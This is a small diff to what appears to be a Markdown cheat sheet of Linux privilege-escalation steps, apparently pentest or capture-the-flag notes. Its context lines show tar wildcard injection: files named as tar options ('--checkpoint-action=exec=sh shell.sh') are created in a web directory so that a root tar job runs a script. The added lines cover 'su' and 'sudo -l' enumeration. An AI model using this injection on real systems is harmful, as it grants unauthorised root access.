@@ -12,7 +12,10 @@ touch "/var/www/html/--checkpoint-action=exec=sh shell.sh"
 touch "/var/www/html/--checkpoint=1"
 ```
 
-# Find files could run as root
+# Login with another user
+`su user`
+
+# Find what files current user could run as root
 `sudo -l`
 
 # Get the log
